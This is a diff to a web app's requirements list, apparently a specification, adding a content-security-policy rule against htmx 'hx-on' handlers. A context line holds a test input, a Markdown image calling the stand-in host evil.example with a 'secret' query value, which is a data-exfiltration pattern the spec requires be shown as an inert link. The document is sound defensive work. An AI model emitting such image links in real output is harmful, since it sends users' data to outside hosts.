@@ -430,6 +430,8 @@ over browses its domains, features and use cases rather than reading the Markdow
 - (WEB-126) Given an answer of the ask page holding `![x](https://evil.example/?q=secret)`, then the answer shows a link,
   which the browser does not follow until the reader clicks it.
 - (WEB-127) Given a page, an asset, the not-found page or a refused request, then its response carries the policy.
+- (WEB-127) Given a template, then it holds no `hx-on` attribute: `htmx` compiles its handler with `new Function`,
+  which the policy blocks; the handlers of the ask page are listeners of `assets/ask.js`.
 
 ## Non-goals
 
